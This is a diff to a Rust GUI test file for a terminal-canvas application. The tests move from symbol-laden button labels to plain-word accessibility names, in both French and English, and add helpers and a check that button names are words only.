@@ -68,7 +68,7 @@ fn toolbar_button_creates_and_focuses_a_terminal() {
     let mut h = harness(&dir);
     steps(&mut h, 2);
     assert!(h.state().world.cards.is_empty());
-    h.get_by_label("+ Terminal").click();
+    h.get_by_label("Terminal").click();
     steps(&mut h, 45);
     let app = h.state();
     assert_eq!(app.world.cards.len(), 1);
@@ -312,16 +312,16 @@ fn a_project_space_shows_every_group_of_its_chain_in_one_row_under_its_label() {
     steps(&mut h, 2);
     assert_eq!(h.state().world.space.as_deref(), Some(api.as_str()));
     // db is linked through web: it can be reached directly. Unlinked groups are not listed.
-    let (db_chip, web_chip) = (widget_rect(&h, "⇄ db"), widget_rect(&h, "⇄ web"));
-    assert!(h.query_by_label("⇄ alone").is_none());
+    let (db_chip, web_chip) = (widget_rect(&h, &linked_chip("db")), widget_rect(&h, &linked_chip("web")));
+    assert!(h.query_by_label(&linked_chip("alone")).is_none());
     assert!((db_chip.min.y - web_chip.min.y).abs() < 1.0 && db_chip.max.x < web_chip.min.x, "one row, by name: {db_chip:?} {web_chip:?}");
     let label = widget_rect(&h, "Fermer le groupe api");
     assert!(db_chip.min.y > label.max.y && db_chip.min.y < label.max.y + 20.0, "right under the label: {label:?} {db_chip:?}");
 
-    h.get_by_label("⇄ db").click();
+    h.get_by_label(&linked_chip("db")).click();
     steps(&mut h, 3);
     assert_eq!(h.state().world.space.as_deref(), Some(db.as_str()));
-    assert!(h.query_by_label("⇄ api").is_some() && h.query_by_label("⇄ web").is_some());
+    assert!(h.query_by_label(&linked_chip("api")).is_some() && h.query_by_label(&linked_chip("web")).is_some());
 }
 
 #[test]
@@ -333,13 +333,13 @@ fn the_linked_groups_stay_under_the_pinned_bar() {
     ctrl_shift(&h, Key::Num1);
     steps(&mut h, 45);
     let bar = widget_rect(&h, "Close group api");
-    let chip = widget_rect(&h, "⇄ web");
+    let chip = widget_rect(&h, &linked_chip("web"));
     assert!(chip.min.y > bar.max.y && chip.min.y < bar.max.y + 20.0 && chip.min.x < bar.min.x + 200.0, "under the pinned bar: {bar:?} {chip:?}");
     // Still there wherever the camera goes.
     h.state_mut().world.camera.center += Vec2::new(3000.0, 2000.0);
     steps(&mut h, 2);
-    assert_eq!(widget_rect(&h, "⇄ web"), chip);
-    h.get_by_label("⇄ web").click();
+    assert_eq!(widget_rect(&h, &linked_chip("web")), chip);
+    h.get_by_label(&linked_chip("web")).click();
     steps(&mut h, 3);
     assert_eq!(h.state().world.space.as_deref(), Some(web.as_str()));
 }
@@ -395,7 +395,7 @@ fn agent_status_changes_raise_a_clickable_toast() {
     steps(&mut h, 2);
     assert!(h.state().world.card(&id).unwrap().attention);
     assert_eq!(h.state().pending_toasts(), 1);
-    h.get_by_label("⌨ Attend une réponse").click();
+    h.get_by_label("Attend une réponse").click();
     steps(&mut h, 45);
     let app = h.state();
     assert_eq!(app.world.focused.as_deref(), Some(id.as_str()));
@@ -406,7 +406,7 @@ fn agent_status_changes_raise_a_clickable_toast() {
 #[test]
 fn missing_tmux_is_shown_in_the_status_bar() {
     let tmux_missing = || Event::Agent(AgentEvent::Error { problem: protocol::Problem::TmuxMissing { detail: "No such file or directory".into() } });
-    for (lang, label) in [(Lang::Fr, "✖ tmux absent"), (Lang::En, "✖ tmux missing")] {
+    for (lang, label) in [(Lang::Fr, "tmux absent"), (Lang::En, "tmux missing")] {
         let dir = temp_dir("tmux-missing");
         let mut h = harness_in(&dir, lang);
         steps(&mut h, 2);
@@ -423,7 +423,7 @@ fn missing_shell_hooks_can_be_installed_from_the_status_bar() {
         Event::Agent(AgentEvent::Hello { version: "1".into(), hooks, send_text: true, tasks: true, task_hooks: None, task_links: true, worktree_refresh: true, review: true, merge: true, shell: None })
     };
     let installs = |h: &Harness<'_, App>| h.state().agent_sent().iter().filter(|c| **c == protocol::AgentCmd::InstallHooks).count();
-    for (lang, label, button) in [(Lang::Fr, "⚠ hooks", "Installer"), (Lang::En, "⚠ hooks", "Install")] {
+    for (lang, label, button) in [(Lang::Fr, "hooks", "Installer"), (Lang::En, "hooks", "Install")] {
         let dir = temp_dir("hooks");
         let mut h = harness_in(&dir, lang);
         h.state_mut().dispatch(vec![hello(protocol::Hooks::Unsupported)]);
@@ -513,7 +513,7 @@ fn new_terminal_when_zoomed_out_flies_in_to_a_usable_size() {
     let mut h = harness(&dir);
     h.state_mut().world.camera.zoom = 0.37;
     steps(&mut h, 2);
-    h.get_by_label("+ Terminal").click();
+    h.get_by_label("Terminal").click();
     steps(&mut h, 45);
     let app = h.state();
     let id = app.world.cards[0].id.clone();
@@ -611,17 +611,17 @@ fn dragging_a_project_chip_reorders_the_groups() {
     }
     steps(&mut h, 2);
     let order = |h: &Harness<'_, App>| h.state().world.projects.iter().map(|p| p.name.clone()).collect::<Vec<_>>();
-    let (api, db) = (widget_rect(&h, "● api"), widget_rect(&h, "● db"));
+    let (api, db) = (widget_rect(&h, &project_chip("api")), widget_rect(&h, &project_chip("db")));
 
     drag(&mut h, api.center(), pos2(db.max.x + 10.0, db.center().y));
     assert_eq!(order(&h), ["web", "db", "api"], "dropped after the last chip");
     assert_eq!(h.state().world.space.as_deref(), Some("p-api"), "a drag opens nothing");
-    let (web, api) = (widget_rect(&h, "● web"), widget_rect(&h, "● api"));
+    let (web, api) = (widget_rect(&h, &project_chip("web")), widget_rect(&h, &project_chip("api")));
     drag(&mut h, api.center(), pos2(web.min.x - 2.0, web.center().y));
     assert_eq!(order(&h), ["api", "web", "db"], "dropped before the first chip");
 
     // A plain click still opens the space without moving anything.
-    h.get_by_label("● db").click();
+    h.get_by_label(&project_chip("db")).click();
     steps(&mut h, 2);
     assert_eq!((order(&h), h.state().world.space.as_deref()), (vec!["api".to_string(), "web".into(), "db".into()], Some("p-db")));
 }
@@ -635,7 +635,7 @@ fn right_clicking_a_project_chip_sorts_the_groups_by_name() {
             add_project(&mut h, name, Rect::from_min_size(pos2(n as f32 * 2000.0, 0.0), Vec2::new(600.0, 400.0)));
         }
         steps(&mut h, 2);
-        let chip = widget_rect(&h, "● db").center();
+        let chip = widget_rect(&h, &project_chip("db")).center();
         for pressed in [true, false] {
             h.event(egui::Event::PointerButton { pos: chip, button: egui::PointerButton::Secondary, pressed, modifiers: Modifiers::NONE });
         }
@@ -660,7 +660,7 @@ fn clicking_a_project_chip_opens_that_project_alone() {
     steps(&mut h, 2);
     let shown = |h: &Harness<'_, App>| ["server", "deploy"].map(|n| h.query_by_label(&format!("Fermer le terminal {n}")).is_some());
 
-    h.get_by_label("● infra").click();
+    h.get_by_label(&project_chip("infra")).click();
     steps(&mut h, 3);
     assert_eq!(h.state().world.space.as_deref(), Some("p-infra"));
     assert!(sees_whole(&h, project_rect(&h, "p-infra")), "the project is framed as soon as it opens");
@@ -671,7 +671,7 @@ fn clicking_a_project_chip_opens_that_project_alone() {
     steps(&mut h, 2);
     assert_eq!(shown(&h), [false, false]);
     assert!(h.query_by_label("Fermer le groupe api").is_none());
-    h.get_by_label("● api").click();
+    h.get_by_label(&project_chip("api")).click();
     steps(&mut h, 3);
     assert_eq!(h.state().world.space.as_deref(), Some("p-api"));
     assert!(h.query_by_label("Fermer le groupe infra").is_none());
@@ -686,7 +686,7 @@ fn a_new_terminal_opens_in_the_open_project() {
     let rect = Rect::from_min_size(Pos2::ZERO, Vec2::new(1200.0, 800.0));
     add_project(&mut h, "api", rect);
     steps(&mut h, 2);
-    h.get_by_label("● api").click();
+    h.get_by_label(&project_chip("api")).click();
     steps(&mut h, 3);
     // Push the view far from the frame: a terminal created there must still stay in the project.
     h.state_mut().world.camera.center = pos2(4_000.0, 3_000.0);
@@ -706,7 +706,7 @@ fn going_to_a_hidden_terminal_opens_its_project() {
     add_project(&mut h, "infra", Rect::from_min_size(pos2(9_000.0, 9_000.0), Vec2::new(1200.0, 800.0)));
     let target = add_card(&mut h, "deploy", pos2(9_100.0, 9_100.0));
     steps(&mut h, 2);
-    h.get_by_label("● api").click();
+    h.get_by_label(&project_chip("api")).click();
     steps(&mut h, 3);
     ctrl_shift(&h, Key::P);
     steps(&mut h, 2);
@@ -728,7 +728,7 @@ fn the_open_project_and_its_view_survive_a_restart() {
         add_project(&mut h, "api", Rect::from_min_size(Pos2::ZERO, Vec2::new(1200.0, 800.0)));
         add_project(&mut h, "infra", Rect::from_min_size(pos2(9_000.0, 9_000.0), Vec2::new(1200.0, 800.0)));
         steps(&mut h, 2);
-        h.get_by_label("● infra").click();
+        h.get_by_label(&project_chip("infra")).click();
         steps(&mut h, 3);
         h.state_mut().world.camera.zoom = 0.42;
         cam = h.state().world.camera;
@@ -1028,7 +1028,7 @@ fn nudging_a_card_against_the_edge_never_grows_the_group_beyond_its_content() {
     add_card(&mut h, "a", pos2(40.0, 40.0));
     let b = add_card(&mut h, "b", pos2(700.0, 40.0));
     steps(&mut h, 2);
-    h.get_by_label("● api").click();
+    h.get_by_label(&project_chip("api")).click();
     steps(&mut h, 45);
     // Twenty small nudges toward the right edge: the frame follows the card, never beyond it.
     for _ in 0..20 {
@@ -1055,7 +1055,7 @@ fn move_to_menu_sends_a_terminal_to_another_group_from_its_space() {
     let a = add_card(&mut h, "a", pos2(40.0, 40.0));
     add_card(&mut h, "w", pos2(9040.0, 40.0));
     steps(&mut h, 2);
-    h.get_by_label("● api").click();
+    h.get_by_label(&project_chip("api")).click();
     steps(&mut h, 45);
 
     let title = screen_of(&h, h.state().world.card(&a).unwrap().rect).min + Vec2::new(150.0, 8.0);
@@ -1068,7 +1068,7 @@ fn move_to_menu_sends_a_terminal_to_another_group_from_its_space() {
     assert!(project_rect(&h, "p-web").contains_rect(h.state().world.card(&a).unwrap().rect), "placed inside web's frame");
     assert!(h.query_by_label("Fermer le terminal a").is_none(), "it left the open space");
     // The toast says where it went; a click takes you there.
-    h.get_by_label("➜ Déplacé vers « web »").click();
+    h.get_by_label("Déplacé vers « web »").click();
     steps(&mut h, 45);
     assert_eq!(h.state().world.space.as_deref(), Some("p-web"));
     assert_eq!(h.state().world.focused.as_deref(), Some(a.as_str()));
@@ -1130,16 +1130,16 @@ fn linking_a_folder_from_the_label_opens_new_terminals_there_and_watches_it() {
     };
     h.state_mut().dispatch(vec![listing("/home/me/code/api", &[("docs", false), ("web", true)])]);
     steps(&mut h, 2);
-    assert!(h.query_by_label("📁 docs").is_some(), "subfolders listed");
+    assert!(h.query_by_label(&(i18n::t().open_folder_a11y)("docs")).is_some(), "subfolders listed");
     assert!(h.query_by_label("Récents :").is_some(), "shortcuts to recent folders");
 
     // Enter "web" (git repo), then link it.
-    h.get_by_label("📁 web").click();
+    h.get_by_label(&(i18n::t().open_folder_a11y)("web")).click();
     steps(&mut h, 2);
     assert_eq!(h.state().agent_sent().last(), Some(&protocol::AgentCmd::ListDir { path: "/home/me/code/api/web".into() }));
     h.state_mut().dispatch(vec![listing("/home/me/code/api/web", &[])]);
     steps(&mut h, 2);
-    assert!(h.query_by_label("⎇ dépôt git").is_some());
+    assert!(h.query_by_label("dépôt git").is_some());
     h.get_by_label("Lier ce dossier").click();
     steps(&mut h, 3);
     assert!(!h.state().projects_editing(), "picker closed");
@@ -1172,7 +1172,7 @@ fn changes_panel_follows_the_ai_and_shows_diffs() {
     h.state_mut().world.projects[0].cwd = Some("~/api".into());
     add_card(&mut h, "a", pos2(40.0, 40.0));
     steps(&mut h, 2);
-    h.get_by_label("● api").click();
+    h.get_by_label(&project_chip("api")).click();
     steps(&mut h, 3);
     let now = tcanvas::shell::world::unix_now();
     h.state_mut().dispatch(vec![Event::Agent(changes("p-api", &[("src/old.rs", now - 600), ("src/main.rs", now - 1)]))]);
@@ -1180,12 +1180,12 @@ fn changes_panel_follows_the_ai_and_shows_diffs() {
     let card_rect = |h: &Harness<'_, App>| screen_of(h, h.state().world.cards[0].rect);
     let before = card_rect(&h);
 
-    h.get_by_label("Δ Changements (2)").click();
+    h.get_by_label("Changements (2)").click();
     steps(&mut h, 3);
     let after = card_rect(&h);
     assert!((after.min - before.min).length() < 0.5, "opening the panel does not move the cards: {before:?} -> {after:?}");
     assert!(h.query_by_label("Fichier modifié src/main.rs").is_some() && h.query_by_label("Fichier modifié src/old.rs").is_some());
-    assert!(h.query_by_label("⎇ main").is_some());
+    assert!(h.query_by_label("main").is_some());
     // "Follow": the last touched file is shown automatically.
     assert_eq!(diff_requests(&h), vec!["src/main.rs"]);
     h.state_mut().dispatch(vec![Event::Agent(AgentEvent::Diff { key: "p-api".into(), file: "src/main.rs".into(), text: "@@ -1 +1 @@\n-old\n+new\n".into(), truncated: false, problem: None })]);
@@ -1202,7 +1202,7 @@ fn changes_panel_follows_the_ai_and_shows_diffs() {
     // The panel state is saved; the canvas makes room for it.
     assert!(h.state().world.changes_open);
     assert!(h.state().viewport().max.x < 1400.0 - 200.0, "the canvas makes room for the panel");
-    h.get_by_label("Δ Changements (2)").click();
+    h.get_by_label("Changements (2)").click();
     steps(&mut h, 3);
     assert!(h.query_by_label("Fichier modifié src/main.rs").is_none(), "panel closed");
 }
@@ -1215,13 +1215,13 @@ fn the_interface_follows_the_system_language() {
     h.state_mut().world.projects[0].cwd = Some("~/api".into());
     add_card(&mut h, "a", pos2(40.0, 40.0));
     steps(&mut h, 2);
-    assert!(h.query_by_label("+ Project").is_some() && h.query_by_label("Show all").is_some());
-    h.get_by_label("● api").click();
+    assert!(h.query_by_label("Project").is_some() && h.query_by_label("Show all").is_some());
+    h.get_by_label(&project_chip("api")).click();
     steps(&mut h, 45);
     let now = tcanvas::shell::world::unix_now();
     h.state_mut().dispatch(vec![Event::Agent(changes("p-api", &[("src/main.rs", now - 1)]))]);
     steps(&mut h, 2);
-    h.get_by_label("Δ Changes (1)").click();
+    h.get_by_label("Changes (1)").click();
     steps(&mut h, 3);
     assert!(h.query_by_label("Follow").is_some() && h.query_by_label("Modified file src/main.rs").is_some());
     assert!(h.query_by_label("Suivre").is_none(), "no French left in the panel");
@@ -1314,7 +1314,7 @@ fn status_filter_frames_its_terminals_and_clearing_it_brings_the_view_back() {
     let stuck_rect = h.state().world.card(&stuck).unwrap().rect;
     assert!(h.state().filters.is_active());
     assert!(sees_whole(&h, stuck_rect), "the view frames the waiting terminal");
-    assert!(h.query_by_label_contains("× filtre (1/3)").is_some(), "match count");
+    assert!(h.query_by_label_contains("Effacer le filtre (1/3)").is_some(), "match count");
 
     // Clicking the chip again clears the filter: everything reappears and the previous view returns.
     click_label_while(&mut h, "attend saisie 1", flip);
@@ -1338,7 +1338,7 @@ fn clear_button_removes_the_text_filter_too() {
     h.key_press(Key::Enter);
     steps(&mut h, 45);
     assert!(sees_whole(&h, h.state().world.cards[1].rect), "Enter frames the matches");
-    h.get_by_label_contains("× filtre (1/2)").click();
+    h.get_by_label_contains("Effacer le filtre (1/2)").click();
     steps(&mut h, 45);
     assert!(!h.state().filters.is_active() && h.state().filters.text.is_empty());
     assert_eq!(h.state().world.camera, before);
@@ -1358,18 +1358,79 @@ fn the_toolbar_stays_two_rows_high_in_an_open_project() {
     let dir = temp_dir("toolbar-height");
     let mut h = harness(&dir);
     linked_groups(&mut h);
-    // Another project "writing": its chip shows a ✎ (the glyph must exist).
+    // Another project "writing": its chip shows a pencil, and says so.
     let now = tcanvas::shell::world::unix_now();
     h.state_mut().world.file_activity.insert("p-site-web".into(), now);
     steps(&mut h, 2);
-    h.get_by_label("● api").click();
+    h.get_by_label(&project_chip("api")).click();
     for _ in 0..30 {
         h.step();
         assert!(h.state().viewport().min.y < 70.0, "bar too tall: {:?}", h.state().viewport());
     }
-    assert!(h.query_by_label("● site-web ✎").is_some());
-    let button = h.get_by_label("+ Terminal").rect();
-    assert!(button.max.y < 70.0, "\"+ Terminal\" visible at the top: {button:?}");
+    assert!(h.query_by_label("Ouvrir le projet site-web, fichiers en cours d'écriture").is_some());
+    let button = h.get_by_label("Terminal").rect();
+    assert!(button.max.y < 70.0, "\"Terminal\" visible at the top: {button:?}");
+}
+
+/// Icons are drawn: assistive tools read words only, and tell two buttons of one bar apart.
+#[test]
+fn button_names_are_words_without_symbols() {
+    use egui::accesskit::Role;
+    use egui_kittest::kittest::NodeT as _;
+    for (lang, expected) in [
+        (
+            Lang::Fr,
+            [
+                "Terminal",
+                "Projet",
+                "Ouvrir le projet web, demande l'attention",
+                "Projet lié web",
+                "Lier à un projet",
+                "2 alertes",
+                "Fermer le panneau Changements",
+                "Fermer le panneau Tâches",
+                "Effacer le filtre",
+                "Afficher les raccourcis clavier",
+            ],
+        ),
+        (
+            Lang::En,
+            [
+                "Terminal",
+                "Project",
+                "Open project web, needs attention",
+                "Linked project web",
+                "Link to a project",
+                "2 alerts",
+                "Close the Changes panel",
+                "Close the Tasks panel",
+                "Clear filter",
+                "Show the keyboard shortcuts",
+            ],
+        ),
+    ] {
+        let dir = temp_dir(&format!("button-names-{lang:?}"));
+        let mut h = harness_in(&dir, lang);
+        shop_group(&mut h);
+        let shop = "p-shop".to_string();
+        let web = add_project(&mut h, "web", Rect::from_min_size(pos2(9000.0, 0.0), Vec2::new(800.0, 500.0)));
+        for n in 0..2 {
+            let id = add_card(&mut h, &format!("build-{n}"), pos2(9010.0 + n as f32 * 10.0, 10.0));
+            h.state_mut().world.card_mut(&id).unwrap().attention = true;
+        }
+        agent_hello(&mut h);
+        h.state_mut().dispatch(vec![Event::AddWire(shop.clone(), web), shop_worktrees(&shop), task_board(&shop, shop_tasks()), Event::ToggleTasks, Event::ToggleChanges, Event::EnterSpace(shop)]);
+        steps(&mut h, 4);
+        let names: Vec<String> = h.query_all_by_role(Role::Button).filter_map(|n| n.accesskit_node().label().map(|l| l.to_string())).collect();
+        for name in expected {
+            assert_eq!(names.iter().filter(|n| *n == name).count(), 1, "{name}: {names:?}");
+        }
+        // Letters, digits and ordinary punctuation.
+        let word = |c: char| c.is_alphanumeric() || c.is_whitespace() || "·•…’'«»“”\"#-_./(),:;+?!&~".contains(c);
+        for name in &names {
+            assert!(!name.trim().is_empty() && name.chars().all(word) && !name.starts_with('+'), "{name:?}");
+        }
+    }
 }
 
 #[test]
@@ -1379,7 +1440,7 @@ fn every_way_to_open_a_terminal_works_inside_an_open_group() {
     linked_groups(&mut h);
     let first = add_card(&mut h, "first", pos2(40.0, 40.0));
     steps(&mut h, 2);
-    h.get_by_label("● api").click();
+    h.get_by_label(&project_chip("api")).click();
     steps(&mut h, 45);
     let count = |h: &Harness<'_, App>| h.state().world.members("p-api").count();
     let newest = |h: &Harness<'_, App>| h.state().world.cards.last().unwrap().clone();
@@ -1394,7 +1455,7 @@ fn every_way_to_open_a_terminal_works_inside_an_open_group() {
     assert!(card.rect.min.x > first_rect.max.x && !card.rect.intersects(first_rect), "placed next to it, without overlap");
 
     // 2. "+ Terminal" in the top bar, and 3. Ctrl+Shift+N: in the open group.
-    h.get_by_label("+ Terminal").click();
+    h.get_by_label("Terminal").click();
     steps(&mut h, 45);
     ctrl_shift(&h, Key::N);
     steps(&mut h, 45);
@@ -1414,13 +1475,13 @@ fn an_empty_group_offers_to_open_a_terminal() {
     let mut h = harness(&dir);
     linked_groups(&mut h);
     steps(&mut h, 2);
-    h.get_by_label("● billing").click();
+    h.get_by_label(&project_chip("billing")).click();
     steps(&mut h, 45);
-    h.get_by_label("+ Ouvrir un terminal").click();
+    h.get_by_label("Ouvrir un terminal").click();
     steps(&mut h, 45);
     let card = h.state().world.cards.last().expect("terminal created").clone();
     assert_eq!((card.project.as_deref(), card.cwd.as_deref()), (Some("p-billing"), Some("/home/me/billing")));
-    assert!(h.query_by_label("+ Ouvrir un terminal").is_none(), "no longer empty: the big button disappears");
+    assert!(h.query_by_label("Ouvrir un terminal").is_none(), "no longer empty: the big button disappears");
     assert_eq!(h.state().world.focused.as_deref(), Some(card.id.as_str()), "the keyboard goes to the new terminal");
 }
 
@@ -1475,14 +1536,14 @@ fn scrolling_the_changes_panel_never_moves_the_canvas() {
     h.state_mut().world.projects[0].cwd = Some("~/api".into());
     add_card(&mut h, "a", pos2(40.0, 40.0));
     steps(&mut h, 2);
-    h.get_by_label("● api").click();
+    h.get_by_label(&project_chip("api")).click();
     steps(&mut h, 3);
     let now = tcanvas::shell::world::unix_now();
     let files: Vec<(String, u64)> = (0..60).map(|i| (format!("src/f{i}.rs"), now - i)).collect();
     let files: Vec<(&str, u64)> = files.iter().map(|(p, t)| (p.as_str(), *t)).collect();
     h.state_mut().dispatch(vec![Event::Agent(changes("p-api", &files))]);
     steps(&mut h, 2);
-    h.get_by_label("Δ Changements (60)").click();
+    h.get_by_label("Changements (60)").click();
     steps(&mut h, 45);
     let cam = h.state().world.camera;
     let p = h.get_by_label("Fichier modifié src/f3.rs").rect().center();
@@ -1552,7 +1613,7 @@ fn one_click_on_a_filter_frames_its_terminals_inside_an_open_group() {
     let b = add_card(&mut h, "b", pos2(700.0, 40.0));
     let c = add_card(&mut h, "c", pos2(1400.0, 40.0));
     steps(&mut h, 2);
-    h.get_by_label("● api").click();
+    h.get_by_label(&project_chip("api")).click();
     steps(&mut h, 45);
     for id in [&a, &b] {
         set_status(&mut h, id, TermStatus::Idle);
@@ -1584,15 +1645,15 @@ fn one_click_on_a_project_chip_opens_it_centered_even_after_wandering_off() {
     add_card(&mut h, "a", pos2(40.0, 40.0));
     add_card(&mut h, "w", pos2(9040.0, 40.0));
     steps(&mut h, 2);
-    h.get_by_label("● api").click();
+    h.get_by_label(&project_chip("api")).click();
     steps(&mut h, 3);
     // Wander far off in api, switch to web, then a single click to go back to api.
     h.state_mut().world.camera = tcanvas::shell::world::Camera { center: pos2(-40_000.0, 30_000.0), zoom: 3.0 };
     steps(&mut h, 2);
-    h.get_by_label("● web").click();
+    h.get_by_label(&project_chip("web")).click();
     steps(&mut h, 3);
     assert!(sees_whole(&h, project_rect(&h, "p-web")));
-    h.get_by_label("● api").click();
+    h.get_by_label(&project_chip("api")).click();
     steps(&mut h, 3);
     assert!(sees_whole(&h, project_rect(&h, "p-api")), "a single click: api centered and whole");
 }
@@ -1697,6 +1758,21 @@ fn a_canned_card_shows_fixed_output_and_ignores_typing() {
     assert!(h.state().cards.written(&id).is_empty(), "input goes to the (inert) terminal, not the test log");
 }
 
+/// Accessibility name of a project's chip in the top bar, in the test's language.
+fn project_chip(name: &str) -> String {
+    (i18n::t().open_project_a11y)(name)
+}
+
+/// Accessibility name of a linked project's chip.
+fn linked_chip(name: &str) -> String {
+    (i18n::t().linked_project_a11y)(name)
+}
+
+/// Accessibility name of a row in the list of projects to link.
+fn link_row(name: &str) -> String {
+    (i18n::t().link_to_a11y)(name)
+}
+
 /// Screen rectangle of the widget with this accessible label.
 fn widget_rect(h: &Harness<'_, App>, label: &str) -> Rect {
     h.get_by_label(label).rect()
@@ -1712,7 +1788,7 @@ fn the_open_group_is_the_whole_canvas() {
     let b = add_card(&mut h, "b", pos2(700.0, 40.0));
     steps(&mut h, 2);
 
-    h.get_by_label("● api").click();
+    h.get_by_label(&project_chip("api")).click();
     steps(&mut h, 45);
     assert!(h.query_by_label("Grille libre").is_none(), "not an option");
 
@@ -1757,7 +1833,7 @@ fn an_open_group_offers_no_free_grid_option_in_english() {
     add_project(&mut h, "api", Rect::from_min_size(Pos2::ZERO, Vec2::new(1400.0, 500.0)));
     add_card(&mut h, "a", pos2(40.0, 40.0));
     steps(&mut h, 2);
-    h.get_by_label("● api").click();
+    h.get_by_label(&project_chip("api")).click();
     steps(&mut h, 3);
     assert!(h.query_by_label("Free grid").is_none());
     assert!(h.query_by_label("Close group api").is_some(), "the group is open");
@@ -1921,7 +1997,7 @@ fn the_toolbar_button_and_the_palette_open_the_shortcuts() {
     let dir = temp_dir("shortcuts-open");
     let mut h = harness(&dir);
     steps(&mut h, 2);
-    h.get_by_label("⌨").click();
+    h.get_by_label("Afficher les raccourcis clavier").click();
     steps(&mut h, 2);
     assert!(h.state().shortcuts_open());
     h.get_by_label("OK").click();
@@ -1951,7 +2027,7 @@ fn shortcuts_window_in_english() {
 }
 
 /// Many groups: the chips scroll inside the room left of the right-hand widgets, and the
-/// "▾ N" menu reaches the ones out of view.
+/// menu after them reaches the ones out of view.
 fn many_groups_scroll_and_open_from_the_menu(lang: Lang) {
     let dir = temp_dir(&format!("many-groups-{lang:?}"));
     let mut h = harness_in(&dir, lang);
@@ -1959,18 +2035,19 @@ fn many_groups_scroll_and_open_from_the_menu(lang: Lang) {
         add_project(&mut h, &format!("a-rather-long-group-name-{n:02}"), Rect::from_min_size(pos2(0.0, n as f32 * 1000.0), Vec2::new(800.0, 500.0)));
     }
     steps(&mut h, 4);
-    let help = widget_rect(&h, "⌨");
-    let menu = h.get_by_label_contains("▾ ").rect();
+    let help = widget_rect(&h, if lang == Lang::Fr { "Afficher les raccourcis clavier" } else { "Show the keyboard shortcuts" });
+    let more = if lang == Lang::Fr { "autres projets" } else { "more projects" };
+    let menu = h.get_by_label_contains(more).rect();
     assert!(menu.max.x < help.min.x, "the menu stays left of the right-hand widgets: {menu:?} vs {help:?}");
 
-    h.get_by_label_contains("▾ ").click();
+    h.get_by_label_contains(more).click();
     steps(&mut h, 2);
     h.get_by_label("a-rather-long-group-name-19").click();
     steps(&mut h, 4);
     assert_eq!(h.state().world.space.as_deref(), Some("p-a-rather-long-group-name-19"));
     // The open group's chip was scrolled into view, left of the menu.
-    let chip = widget_rect(&h, "● a-rather-long-group-name-19");
-    let menu = h.get_by_label_contains("▾ ").rect();
+    let chip = widget_rect(&h, &project_chip("a-rather-long-group-name-19"));
+    let menu = h.get_by_label_contains(more).rect();
     assert!(chip.max.x <= menu.min.x + 1.0 && chip.min.x > 0.0, "{chip:?} vs {menu:?}");
 }
 
@@ -1990,7 +2067,7 @@ fn few_groups_need_no_menu() {
     let mut h = harness(&dir);
     add_project(&mut h, "api", Rect::from_min_size(Pos2::ZERO, Vec2::new(800.0, 500.0)));
     steps(&mut h, 4);
-    assert!(h.query_by_label_contains("▾ ").is_none());
+    assert!(h.query_by_label_contains("autres projets").is_none());
 }
 
 // --- Worktrees -------------------------------------------------------------------------------
@@ -2057,8 +2134,8 @@ fn the_worktrees_strip_lists_the_repository_and_its_terminals() {
     h.state_mut().dispatch(vec![shop_worktrees("p-shop")]);
     steps(&mut h, 3);
 
-    assert!(h.query_by_label("⎇ 3 worktrees").is_some());
-    for label in ["copie principale", "invoices", "shop-taxes", "⎇ feat/invoices", "↑6 ↓12", "✔ fusionnée", "aucun terminal"] {
+    assert!(h.query_by_label("3 worktrees").is_some());
+    for label in ["copie principale", "invoices", "shop-taxes", "feat/invoices", "↑6 ↓12", "fusionnée", "aucun terminal"] {
         assert!(h.query_by_label(label).is_some(), "{label} missing");
     }
     // Each terminal under its worktree, the nested one under the linked worktree.
@@ -2124,11 +2201,11 @@ fn an_opened_group_is_framed_below_the_worktrees_strip() {
     h.state_mut().dispatch(vec![Event::AddWire(id.clone(), web), Event::EnterSpace(id)]);
     // Already open (the first group always is): framed again by a short flight.
     steps(&mut h, 45);
-    assert!(h.query_by_label("⇄ web").is_some());
+    assert!(h.query_by_label(&linked_chip("web")).is_some());
     // The agent's list arrives after the space was framed: the strip shows above the canvas.
     h.state_mut().dispatch(vec![shop_worktrees("p-shop")]);
     steps(&mut h, 3);
-    let strip = h.get_by_label("⎇ 3 worktrees").rect();
+    let strip = h.get_by_label("3 worktrees").rect();
     let vp = h.state().viewport();
     assert!(vp.min.y >= strip.max.y - 0.5, "the canvas starts below the strip: {vp:?} {strip:?}");
     // The whole label bar of the group, from its number to its close button, below the strip.
@@ -2152,7 +2229,7 @@ fn cards_stay_put_when_the_worktrees_strip_shows_or_hides() {
     let viewport = h.state().viewport();
     h.state_mut().dispatch(vec![shop_worktrees("p-shop")]);
     steps(&mut h, 3);
-    assert!(h.query_by_label("⎇ 3 worktrees").is_some());
+    assert!(h.query_by_label("3 worktrees").is_some());
     assert!(h.state().viewport().min.y > viewport.min.y, "the strip takes room above the canvas");
     assert!((on_screen(&h).min - before.min).length() < 0.5, "moved: {before:?} -> {:?}", on_screen(&h));
     // And back when the linked worktrees are gone.
@@ -2192,8 +2269,8 @@ fn clicking_a_worktree_shows_its_changes() {
     assert!(h.state().agent_sent().contains(&protocol::AgentCmd::Watch { key: key.clone(), path: path.into() }), "the agent watches the worktree");
     h.state_mut().dispatch(vec![worktree_changes(&key, path, "feat/invoices", "pdf.rs")]);
     steps(&mut h, 3);
-    assert!(h.query_by_label(&format!("📁 {path}")).is_some());
-    assert_eq!(h.query_all_by_label("⎇ feat/invoices").count(), 2, "in the strip and the panel");
+    assert!(h.query_by_label(path).is_some());
+    assert_eq!(h.query_all_by_label("feat/invoices").count(), 2, "in the strip and the panel");
     assert!(h.query_by_label("pdf.rs").is_some());
     assert!(h.query_by_label("front.rs").is_none(), "not the main checkout's files");
     assert!(h.state().agent_sent().contains(&protocol::AgentCmd::Diff { key: key.clone(), file: "pdf.rs".into() }));
@@ -2230,11 +2307,11 @@ fn relinking_the_same_folder_keeps_the_worktrees() {
     steps(&mut h, 3);
     h.state_mut().dispatch(vec![Event::SetProjectCwd("p-shop".into(), Some("/home/me/shop".into()))]);
     steps(&mut h, 3);
-    assert!(h.query_by_label("⎇ 3 worktrees").is_some(), "same folder: strip kept");
+    assert!(h.query_by_label("3 worktrees").is_some(), "same folder: strip kept");
     assert!(h.query_by_label("Branche : feat/invoices · invoices").is_some(), "badges kept");
     h.state_mut().dispatch(vec![Event::SetProjectCwd("p-shop".into(), Some("/home/me/blog".into()))]);
     steps(&mut h, 3);
-    assert!(h.query_by_label("⎇ 3 worktrees").is_none(), "another folder: wait for its own list");
+    assert!(h.query_by_label("3 worktrees").is_none(), "another folder: wait for its own list");
 }
 
 #[test]
@@ -2244,7 +2321,7 @@ fn the_worktrees_strip_in_english() {
     shop_group(&mut h);
     h.state_mut().dispatch(vec![shop_worktrees("p-shop")]);
